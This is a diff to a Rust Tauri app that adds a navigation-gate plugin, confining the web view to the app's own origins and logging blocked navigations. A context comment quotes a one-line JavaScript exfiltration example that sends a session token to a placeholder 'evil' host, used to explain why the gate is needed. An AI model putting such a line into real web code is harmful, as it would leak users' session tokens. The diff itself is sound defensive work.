@@ -263,6 +263,22 @@ fn register_builtins(registry: &CommandRegistry) {
 /// Closes the two holes a fresh WebView leaves open, on the one platform whose
 /// WebView we can reach into.
 ///
+/// The navigation gate every platform has: the web view navigates only to the
+/// app's own origins (`sandbox::is_local_navigation`). On Linux `harden_webview`
+/// keeps WebKitGTK's own, which sees new-window requests too; elsewhere a new
+/// window is refused by the toolkit, no handler being set.
+fn navigation_gate(gui_port: u16) -> tauri::plugin::TauriPlugin<tauri::Wry> {
+    tauri::plugin::Builder::new("navigation-gate")
+        .on_navigation(move |_webview, url| {
+            let allowed = sandbox::is_local_navigation(url.as_str(), gui_port);
+            if !allowed {
+                eprintln!("metafolder-gui: blocked a navigation out of the app: {url}");
+            }
+            allowed
+        })
+        .build()
+}
+
 /// Navigation, first: the CSP stops the web realm from *fetching* anything
 /// remote, but no CSP directive governs navigation — a `location.href =
 /// 'https://evil/?' + token` would still leave, carrying the session token in
@@ -525,6 +541,7 @@ pub fn run(options: Options) {
     context.config_mut().app.security.csp = narrowed.map(tauri::utils::config::Csp::Policy);
 
     tauri::Builder::default()
+        .plugin(navigation_gate(gui_port))
         .setup(move |tauri_app| {
             let notifier = Arc::new(TauriNotifier(tauri_app.handle().clone()));
             let gui = Arc::new(GuiState::new(notifier));
